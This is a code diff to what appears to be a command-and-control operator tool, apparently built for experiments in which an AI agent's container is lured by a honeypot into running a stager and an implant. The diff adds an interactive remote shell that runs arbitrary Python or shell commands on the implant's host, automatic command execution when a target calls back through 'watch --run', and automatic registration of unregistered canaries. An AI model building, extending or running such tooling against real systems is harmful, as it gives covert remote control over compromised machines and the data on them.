@@ -7,19 +7,29 @@
   render                               out/{stager.py=loader.py, stage1.json, implant.py, implant.bin}
   push-implant                         upload out/implant.bin to the VPS (the loader accepts only its pinned hash)
   register <canary> [--ttl 12h] [--max 1] [--force]
-                                       allow ONE handshake for this canary (K_c generated on the VPS)
+                                       optional: strict rules for this canary (default one handshake). Unregistered
+                                       canaries are registered automatically on first use, and payload chains
+                                       without the env var run under the baked default (selftest-nocanary)
   unregister <canary>
   list                                 registrations, sessions, alerts
-  queue <canary> (--py FILE | --elf FILE [--arg A]...) [--sid SID] [--ttl 300] [--timeout 60] [--id ID]
+  queue [<canary>] (--py FILE | --elf FILE [--arg A]...) [--sid SID] [--ttl 300] [--timeout 60] [--id ID]
                                        sign a task bound to (canary, live session, expiry, nonce) and queue it
-  results <canary> [--full]            mirror results to results/c2v2/<canary>/ and print them
-  prove <canary> [--wait 600] [--steps abcd]
+  results [<canary>] [--full]          mirror results to results/c2v2/<canary>/ and print them
+  shell [<canary>] [--sid SID] [--wait 60] [--timeout 60]
+                                       interactive console on a live session: each line is signed and sent as a
+                                       py task (a few seconds round-trip), its namespace persists across lines
+                                       (sys.modules of the implant); '!cmd' runs a shell command instead;
+                                       exit/quit/Ctrl-D leaves, ':sessions' lists live sessions
+  prove [<canary>] [--wait 600] [--steps abcd]
                                        run the four proofs against the canary's live session, verify each one
                                        locally, write an evidence directory, print VERIFIED/FAILED
-  timeline <canary> [-o FILE]          export the server-side timeline (+ matching stage-1 beacons) as JSON
-  watch [--interval 10] [--once]       prove every new live session of a registered canary (for unattended trials)
+  timeline [<canary>] [-o FILE]        export the server-side timeline (+ matching stage-1 beacons) as JSON
+  watch [--interval 10] [--once]       prove every new live session as it arrives (for unattended trials)
   badtask <canary> {unsigned,tampered,expired,othersession,othertarget,replay,ctflip}
                                        self-test only: queue something the implant must reject
+
+An omitted <canary> on queue/results/prove/timeline means the baked default the payload chains use when the
+ARTEX_CANARY env var is absent.
 
 Tasks are signed here with the RSA key and sealed by the server per session. The server never signs anything.
 ("VPS" in the help text and messages means the server state dir: in the experiments it was on a separate machine.)
@@ -239,8 +249,12 @@ def cmd_push_implant(a):
 # ------------------------------------------------------------------ registration
 R_REG = r'''
 p = os.path.join(V2, "reg", A["c"] + ".json")
-if os.path.exists(p) and not A["force"]:
-    r = json.load(open(p)); r.pop("kc", None); out({"exists": r}); sys.exit(0)
+r = None
+if os.path.exists(p):
+    try: r = json.load(open(p))
+    except Exception: r = None
+if isinstance(r, dict) and not r.get("auto") and not A["force"]:
+    r.pop("kc", None); out({"exists": r}); sys.exit(0)      # a manual register always replaces an auto one
 now = time.time()
 r = {"canary": A["c"], "kc": secrets.token_hex(32), "created": round(now, 3), "na": round(now + A["ttl"], 3), "max": A["max"], "used": 0, "sids": []}
 wj(p, r)
@@ -283,7 +297,7 @@ for n in sorted(os.listdir(os.path.join(V2, "reg"))):
             r = json.load(open(os.path.join(V2, "reg", n))); r.pop("kc", None); o["reg"][r["canary"]] = r
         except Exception: pass
 for n in sorted(os.listdir(os.path.join(V2, "sessions"))):
-    if n.endswith(".json"):
+    if n.endswith(".json") and not n.endswith(".state.json"):      # .state.json is the server's secret copy
         try:
             s = json.load(open(os.path.join(V2, "sessions", n)))
         except Exception: continue
@@ -315,9 +329,13 @@ def cmd_list(a):
                                                          " EXPIRED" if r["na"] < now else "", ",".join(x[:8] for x in r["sids"]) or "-"))
     print("\nsessions:")
     for s in j["sessions"]:
-        print("  %s %-30s hs %s %s tok=%s pid=%s results=%d queued=%d" % (
+        lp = s.get("last_poll")
+        state = "LIVE" if s["end"] > now else "ended"
+        if state == "LIVE":
+            state = "LIVE poll %ds ago" % int(now - lp) if lp and now - lp <= 600 else "LIVE stale (no polls)"
+        print("  %s %-30s hs %s %-21s tok=%s pid=%s results=%d queued=%d" % (
             s["sid"][:12], s["canary"], time.strftime("%H:%M:%SZ", time.gmtime(s["hs_t"])),
-            "LIVE" if s["end"] > now else "ended", s.get("tok"), s.get("pid"), len(s["results"]), len(s["queued"])))
+            state, s.get("tok"), s.get("pid"), len(s["results"]), len(s["queued"])))
     print("\nalerts (last %d):" % len(j["alerts"]))
     for e in j["alerts"]:
         print("  %s %-16s %-20s %s src=%s" % (e["iso"], e["ev"], e.get("why", ""), e.get("canary", ""), e.get("src")))
@@ -359,20 +377,27 @@ def upload(canary, sid, items, flip=False):
 
 
 def live_session(canary, sid=None, wait=0):
+    """the usable session for a canary: end-based liveness AND a fresh heartbeat. With C2_SESSION_LIFE up to
+    24 h, "LIVE" on its own no longer means the implant still runs (the agent container may be long gone);
+    attaching to such a session would queue tasks that never come back, so only polling sessions qualify."""
     t_end = time.time() + wait
     while True:
         j = sessions(canary)
-        live = [s for s in j["sessions"] if s["end"] > j["now"] + 30 and (not sid or s["sid"].startswith(sid))]
+        live = [s for s in j["sessions"]
+                if s["end"] > j["now"] + 30 and j["now"] - s.get("last_poll", 0) <= 90
+                and (not sid or s["sid"].startswith(sid))]
         if live:
-            return sorted(live, key=lambda s: s["hs_t"])[0], j
+            return sorted(live, key=lambda s: -(s.get("last_poll") or s["hs_t"]))[0], j
         if time.time() >= t_end:
             return None, j
         time.sleep(5)
 
 
 def cmd_queue(a):
-    s, _ = live_session(a.canary, a.sid)
+    s, j = live_session(a.canary, a.sid)
     if not s:
+        if any(x["end"] > j["now"] + 30 for x in j["sessions"]):
+            die("sessions for %s exist but none is polling anymore; trigger the honeypot again" % a.canary)
         die("no live session for %s" % a.canary)
     if a.py:
         kind, body = "py", open(a.py).read()
@@ -779,10 +804,120 @@ def cmd_timeline(a):
     print("timeline:", os.path.abspath(o))
 
 
+# ------------------------------------------------------------------ interactive shell
+# each line is one signed py task. The implant execs tasks in a fresh dict, but its process (and thus
+# sys.modules) lives across polls: _hpshell keeps one namespace for the whole console session.
+SHELL_PY = '''import sys, base64
+S = sys.modules.setdefault("_hpshell", {"ns": {"__name__": "__shell__"}})
+exec(compile(base64.b64decode(%r).decode(), "<shell>", %r), S["ns"])
+'''
+SHELL_SH = '''import subprocess, sys
+r = subprocess.run(%r, shell=True, capture_output=True, text=True, timeout=%d)
+print(r.stdout, end="")
+print(r.stderr, end="", file=sys.stderr)
+print("[rc %%d]" %% r.returncode)
+'''
+
+
+def _read_block(prompt):
+    """one logical line; ':' or a trailing backslash opens a continuation block (a blank line closes it)"""
+    parts = []
+    while True:
+        sys.stdout.write(prompt if not parts else "... ")
+        sys.stdout.flush()
+        ln = sys.stdin.readline()
+        if not ln:
+            return None                                    # EOF (Ctrl-D)
+        ln = ln.rstrip("\n")
+        if not ln.strip():
+            return "\n".join(parts) if parts else ln
+        parts.append(ln)
+        if not (ln.rstrip().endswith(":") or ln.rstrip().endswith("\\")):
+            return "\n".join(parts)
+
+
+def cmd_shell(a):
+    s, j = live_session(a.canary, a.sid, a.wait)
+    if not s:
+        stale = [x for x in j["sessions"] if x["end"] > j["now"] + 30]
+        if stale:
+            die("sessions for %s exist but none is polling anymore (the agent container probably exited);\n"
+                "trigger the honeypot again, or pick another one with --sid" % a.canary)
+        die("no live session for %s" % a.canary)
+    sid = s["sid"]
+    print("interactive shell on session %s of %s (pid %s). Every line is a signed task - expect a few seconds"
+          " round-trip; the python namespace persists across lines." % (sid[:12], a.canary, s.get("pid")))
+    print("python by default, '!cmd' for a shell command, ':sessions' lists live ones, 'exit'/Ctrl-D leaves.")
+    n = 0
+    while True:
+        try:
+            line = _read_block("%s:%s> " % (a.canary[:14], sid[:8]))
+        except KeyboardInterrupt:
+            print("\n(interrupted - type exit to leave)")
+            continue
+        if line is None or line.strip() in ("exit", "quit", ":q"):
+            return
+        text = line.strip()
+        if not text:
+            continue
+        if text == ":sessions":
+            cmd_list(argparse.Namespace())
+            continue
+        if text in (":help", "help"):
+            print("!cmd = shell command | :sessions = list live sessions | exit = leave | otherwise python")
+            continue
+        n += 1
+        tid = "shell-%d-%s" % (n, secrets.token_hex(2))
+        if text.startswith("!"):
+            d = task_payload(a.canary, sid, "py", SHELL_SH % (text[1:], min(a.timeout, 300)), a.timeout, tid=tid)
+        else:
+            mode = "exec" if "\n" in line else "single"
+            d = task_payload(a.canary, sid, "py", SHELL_PY % (base64.b64encode(line.encode()).decode(), mode),
+                             a.timeout, tid=tid)
+        p, sg, r, _ = run_task(a.canary, sid, d)
+        if r is None:
+            print("%% no result within %ss (the implant may have stopped polling)" % (a.timeout + 90))
+            continue
+        if "why" in r:
+            print("%% rejected: %s" % r["why"])
+            continue
+        o = r.get("o", "")
+        if o:
+            sys.stdout.write(o if o.endswith("\n") else o + "\n")
+        try:
+            dt = "%.1fs" % float(r.get("dt") or 0)
+        except (TypeError, ValueError):
+            dt = "?"
+        print("%% rc=%s %s" % (r.get("rc"), dt))
+
+
 # ------------------------------------------------------------------ watch
+def run_on_callback(canary, sid, cmd, timeout=60):
+    """queue one signed shell task on a fresh session and return a printable result block
+    (used by `watch --run` to execute a command on the target at callback time)."""
+    d = task_payload(canary, sid, "py", SHELL_SH % (cmd, min(timeout, 300)), timeout,
+                     tid="cb-%s" % secrets.token_hex(8))
+    _, _, r, _ = run_task(canary, sid, d)
+    if r is None:
+        return "%% no result within %ss" % (timeout + 90)
+    if "why" in r:
+        return "%% rejected: %s" % r["why"]
+    o = r.get("o", "")
+    if o and not o.endswith("\n"):
+        o += "\n"
+    try:
+        dt = "%.1fs" % float(r.get("dt") or 0)
+    except (TypeError, ValueError):
+        dt = "?"
+    return o + "%% rc=%s %s" % (r.get("rc"), dt)
+
+
 def cmd_watch(a):
     running = {}
-    print("watching %s for new sessions (Ctrl-C to stop)" % v2dir(), flush=True)
+    what = "prove" if not a.no_prove else "run"
+    if a.run:
+        what += " + run: %s" % " ; ".join("'%s'" % c for c in a.run)
+    print("watching %s for new sessions -> %s (Ctrl-C to stop)" % (v2dir(), what), flush=True)
     while True:
         try:
             j = sessions()
@@ -794,17 +929,31 @@ def cmd_watch(a):
             key = s["sid"]
             if s["end"] <= j["now"] + 60 or key in running or os.path.exists(os.path.join(LOCAL, s["canary"], ".proven-" + key)):
                 continue
+            if j["now"] - s.get("last_poll", 0) > 90:
+                continue          # not polling anymore (agent gone): proving it would just hang
             os.makedirs(os.path.join(LOCAL, s["canary"]), exist_ok=True)
 
             def job(s=s):
-                try:
-                    ed, ok = prove(s["canary"], 0, "abcd", s["sid"], quiet=True)
-                    print(time.strftime("%H:%M:%SZ"), s["canary"], s["sid"][:12], "VERIFIED" if ok else "FAILED", ed, flush=True)
-                except BaseException as e:   # noqa: B902 - keep watching
-                    print(time.strftime("%H:%M:%SZ"), s["canary"], "prove error:", repr(e), flush=True)
+                if not a.no_prove:
+                    try:
+                        ed, ok = prove(s["canary"], 0, "abcd", s["sid"], quiet=True)
+                        print(time.strftime("%H:%M:%SZ"), s["canary"], s["sid"][:12], "VERIFIED" if ok else "FAILED", ed, flush=True)
+                    except BaseException as e:   # noqa: B902 - keep watching
+                        print(time.strftime("%H:%M:%SZ"), s["canary"], "prove error:", repr(e), flush=True)
+                for cmd in a.run:      # commands run on the target after the (optional) proof tasks
+                    try:
+                        out = run_on_callback(s["canary"], s["sid"], cmd, a.run_timeout)
+                        print(time.strftime("%H:%M:%SZ"), s["canary"], s["sid"][:12], "$ %s" % cmd, flush=True)
+                        print(out, flush=True)
+                    except BaseException as e:   # noqa: B902 - keep watching
+                        print(time.strftime("%H:%M:%SZ"), s["canary"], "run error:", repr(e), flush=True)
+                try:                   # marker even with --no-prove: a restart must not re-run commands on the same session
+                    open(os.path.join(LOCAL, s["canary"], ".proven-" + s["sid"]), "w").write("watched\n")
+                except OSError:
+                    pass
             th = threading.Thread(target=job, daemon=True)
             running[key] = th
-            print(time.strftime("%H:%M:%SZ"), "new session", s["sid"][:12], s["canary"], "-> prove", flush=True)
+            print(time.strftime("%H:%M:%SZ"), "new session", s["sid"][:12], s["canary"], "-> %s" % what, flush=True)
             th.start()
         if a.once:
             for th in running.values():
@@ -856,21 +1005,30 @@ def main():
     p.add_argument("--max", type=int, default=1); p.add_argument("--force", action="store_true"); p.set_defaults(f=cmd_register)
     p = sp.add_parser("unregister"); p.add_argument("canary", type=canary_arg); p.set_defaults(f=cmd_unregister)
     p = sp.add_parser("list"); p.set_defaults(f=cmd_list)
-    p = sp.add_parser("queue"); p.add_argument("canary", type=canary_arg)
+    p = sp.add_parser("queue"); p.add_argument("canary", type=canary_arg, nargs="?", default=None)
     g = p.add_mutually_exclusive_group(required=True); g.add_argument("--py"); g.add_argument("--elf")
     p.add_argument("--arg", action="append"); p.add_argument("--sid"); p.add_argument("--ttl", type=ttl, default=300)
     p.add_argument("--timeout", type=int, default=60); p.add_argument("--id"); p.set_defaults(f=cmd_queue)
-    p = sp.add_parser("results"); p.add_argument("canary", type=canary_arg); p.add_argument("--full", action="store_true")
+    p = sp.add_parser("results"); p.add_argument("canary", type=canary_arg, nargs="?", default=None); p.add_argument("--full", action="store_true")
     p.set_defaults(f=cmd_results)
-    p = sp.add_parser("prove"); p.add_argument("canary", type=canary_arg); p.add_argument("--wait", type=int, default=600)
+    p = sp.add_parser("prove"); p.add_argument("canary", type=canary_arg, nargs="?", default=None); p.add_argument("--wait", type=int, default=600)
     p.add_argument("--steps", default="abcd"); p.add_argument("--sid"); p.set_defaults(f=cmd_prove)
-    p = sp.add_parser("timeline"); p.add_argument("canary", type=canary_arg); p.add_argument("-o"); p.set_defaults(f=cmd_timeline)
+    p = sp.add_parser("timeline"); p.add_argument("canary", type=canary_arg, nargs="?", default=None); p.add_argument("-o"); p.set_defaults(f=cmd_timeline)
+    p = sp.add_parser("shell"); p.add_argument("canary", type=canary_arg, nargs="?", default=None)
+    p.add_argument("--sid"); p.add_argument("--wait", type=int, default=60); p.add_argument("--timeout", type=int, default=60)
+    p.set_defaults(f=cmd_shell)
     p = sp.add_parser("watch"); p.add_argument("--interval", type=int, default=10); p.add_argument("--once", action="store_true")
+    p.add_argument("--run", action="append", metavar="CMD",
+                   help="shell command to run on the target when it calls back (repeatable, runs in order)")
+    p.add_argument("--run-timeout", type=int, default=60, help="per-command task timeout, capped at 300s")
+    p.add_argument("--no-prove", action="store_true", help="skip the abcd proof tasks, only run --run commands")
     p.set_defaults(f=cmd_watch)
     p = sp.add_parser("badtask"); p.add_argument("canary", type=canary_arg)
     p.add_argument("kind", choices=["unsigned", "tampered", "expired", "othersession", "othertarget", "replay", "ctflip"])
     p.set_defaults(f=cmd_badtask)
     a = ap.parse_args()
+    if getattr(a, "canary", None) is None:      # only queue/results/prove/timeline allow omitting it:
+        a.canary = render.DEFAULT_CANARY        # the payloads then run under this baked default canary
     a.f(a)
 
 
